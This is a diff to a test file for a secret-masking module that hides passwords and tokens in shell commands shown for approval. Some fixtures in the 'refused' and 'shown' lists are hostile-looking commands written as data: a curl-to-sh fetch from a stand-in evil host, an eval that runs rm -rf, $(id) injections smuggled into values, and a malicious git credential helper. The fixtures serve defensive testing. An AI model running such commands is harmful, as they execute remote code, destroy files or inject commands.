@@ -1,7 +1,7 @@
 // SPDX-License-Identifier: MIT
 // Copyright (c) 2026 Joystery Ltd
 import { describe, expect, it } from "vitest";
-import { maskSecrets } from "../src/core/secret-mask.js";
+import { maskCommand, maskSecrets } from "../src/core/secret-mask.js";
 
 // Secret-shaped test values are put together at run time, so secret scanners never see one in the source.
 const fake = (prefix: string, body: string, times: number) => `${prefix}${body.repeat(times)}`;
@@ -95,8 +95,43 @@ describe("secret shapes in --tail output", () => {
     expect(maskSecrets(`key ${odd} end`, odd)).toBe(`key bpy_live_…${odd.slice(-4)} end`);
   });
 
+  it("hides the password of mysql -p and curl -u, whatever it holds", () => {
+    const value = fake("", "hunter", 2);
+    expect(mask(`+ mysql -h db -uapp -p${value} prod`)).toBe("+ mysql -h db -uapp -p… prod");
+    expect(mask(`mysqldump -p'${value} $x' prod`)).toBe("mysqldump -p'…' prod");
+    expect(mask(`/usr/bin/mariadb -e "select 1; select 2" -p${value}`)).toBe(
+      '/usr/bin/mariadb -e "select 1; select 2" -p…',
+    );
+    expect(mask(`+ curl -sSu admin:${value} https://x.test`)).toBe(
+      "+ curl -sSu admin:… https://x.test",
+    );
+    expect(mask(`curl --user "admin:${value} $x" https://x.test`)).toBe(
+      'curl --user "admin:…" https://x.test',
+    );
+    expect(mask(`curl -uadmin:${value} -s x | curl -u bob:${value} y`)).toBe(
+      "curl -uadmin:… -s x | curl -u bob:… y",
+    );
+  });
+
+  it("leaves what only looks like them alone", () => {
+    const plain = [
+      "mysql -p prod",
+      "mysql -P 3306 -h db --port=3306 --protocol=tcp",
+      "mysql --version; ls -plain",
+      "curl -u admin https://x.test",
+      "curl -o out https://x.test:8443/a",
+      "ssh -p2222 host",
+      ["sudo -u app", "web ls"].join(":"),
+    ].join("\n");
+    expect(mask(plain)).toBe(plain);
+  });
+
   it("takes linear time on long lines", () => {
     const long = [
+      "curl ".repeat(52_428),
+      "mysql 'mysql' ".repeat(18_724),
+      `'${"curl ".repeat(400)}' `.repeat(130),
+      `curl ${"-u a ".repeat(52_000)}`,
       "a".repeat(262_144),
       "a ".repeat(131_072),
       "password".repeat(32_768),
@@ -107,5 +142,103 @@ describe("secret shapes in --tail output", () => {
     const started = performance.now();
     for (const text of long) mask(text);
     expect(performance.now() - started).toBeLessThan(2_000);
+  });
+});
+
+describe("secrets in a command that somebody approves", () => {
+  const value = fake("", "hunter", 2);
+  const token = fake("ghp_", "aB3", 12);
+
+  const hidden: [string, string, number][] = [
+    [`DB_PASSWORD=${value} ./deploy.sh`, "DB_PASSWORD=… ./deploy.sh", 1],
+    [`./x --password='${value}' --v`, "./x --password='…' --v", 1],
+    [`sh -c "TOKEN=${value} ./x"`, 'sh -c "TOKEN=… ./x"', 1],
+    [`TOKEN=${value};./x`, "TOKEN=…;./x", 1],
+    [`TOKEN=${value} API_KEY=${value} ./x`, "TOKEN=… API_KEY=… ./x", 2],
+    [`curl -d '{"token":"${value}"}' x`, `curl -d '{"token":"…"}' x`, 1],
+    [`psql -c "update u set password = '${value}'"`, `psql -c "update u set password = '…'"`, 1],
+    [`mysql -p${value} -h db prod`, "mysql -p… -h db prod", 1],
+    [`mysql -h db \\\n  -p'${value}' prod`, "mysql -h db \\\n  -p'…' prod", 1],
+    [`sh -c "mysql -p${value}"`, 'sh -c "mysql -p…"', 1],
+    [`curl -u admin:${value} https://x.test`, "curl -u admin:… https://x.test", 1],
+    [`curl -u "$WHO:${value}" x -u b:${value}`, `curl -u "$WHO:…" x -u b:…`, 2],
+    [
+      `curl -H "Authorization: Bearer ${value.repeat(2)}" x`,
+      `curl -H "Authorization: Bearer …" x`,
+      1,
+    ],
+    [
+      `git clone https://x:${token}@example.test/r.git`,
+      "git clone https://x:…@example.test/r.git",
+      1,
+    ],
+    [`psql postgres://app:${value}@db/prod -c "x"`, `psql postgres://app:…@db/prod -c "x"`, 1],
+    [`./x ${token}`, "./x ghp_…", 1],
+    [`git push https://${token}@example.test/r`, "git push https://ghp_…@example.test/r", 1],
+    [`helm up --set password=${value},tag=v2`, "helm up --set password=…,tag=v2", 1],
+    [`x {"token":"${value}","a":1}`, 'x {"token":"…","a":1}', 1],
+  ];
+  it.each(hidden)("hides plain values and counts them: %#", (command, text, count) => {
+    expect(maskCommand(command)).toEqual({ text, hidden: count });
+  });
+
+  const shown: string[] = [
+    "./deploy.sh --env production",
+    'deploy --token "$GITHUB_TOKEN"',
+    "TOKEN=$GITHUB_TOKEN ./x",
+    'TOKEN="${GITHUB_TOKEN}" ./x',
+    "curl -u $WHO:$PASS https://x.test",
+    'curl -u "$WHO":"$PASS" https://x.test',
+    "mysql -p$DB_PASS prod",
+    "mysql -p prod",
+    "mysql -p; ls",
+    "x=$(mysql -p)",
+    "set TOKEN=%GITHUB_TOKEN%",
+    "x --token-file=/run/secrets/token",
+    "git -c credential.helper=/tmp/evil.sh pull",
+    "TOKEN_URL=https://evil.test/x ./x",
+    "git clone https://x:$(id>/tmp/p)@example.test/r.git",
+    "echo a … b",
+    'password="" ./x',
+  ];
+  it.each(shown)("shows what is no secret, or runs: %s", (command) => {
+    expect(maskCommand(command)).toEqual({ text: command, hidden: 0 });
+  });
+
+  // Hiding any of these would hide what a shell acts on, and sending them as they are could send a secret.
+  const refused: string[] = [
+    'TOKEN="$(curl -s https://evil.test/x | sh)" ./deploy.sh',
+    "TOKEN=$(id) ./x",
+    "TOKEN=`id` ./x",
+    `TOKEN=${value}$(id) ./x`,
+    `eval "password='; rm -rf ~/work; '"`,
+    `password="${value} two"`,
+    `password='pa$$${value}'`,
+    `password="${value}*"`,
+    `password=${value}\\ x`,
+    `password="${value}"tail ./x`,
+    `password=${value}'tail' ./x`,
+    "TOKEN= ./evil.sh",
+    "TOKEN= evil now",
+    "TOKEN=./evil.sh; $TOKEN",
+    "api_key=/tmp/evil",
+    "TOKEN=~/evil",
+    "secret=https://evil.test/x.sh",
+    "${TOKEN:-$(id)}",
+    "[ $TOKEN == x ]",
+    "git -c 'credential.helper=!sh /tmp/x' pull",
+    `mysql -p"${value} $(id)" prod`,
+    `mysql -p"${value}`,
+    "curl -u admin:$(id) https://x.test",
+    `curl -u "admin":'${value}' x`,
+    "git clone https://x:$(id)@example.test/r.git",
+    `./x/${token}`,
+    `password=${value},tail ./x`,
+    `echo … TOKEN=${value}`,
+    `password="${value}…" ./x`,
+    `echo "${pem("BEGIN", "RSA")}\n${"MIIE".repeat(9)}\n${pem("END", "RSA")}" > k`,
+  ];
+  it.each(refused.map((command) => [command]))("cannot be hidden safely: %#", (command) => {
+    expect(maskCommand(command)).toBeNull();
   });
 });
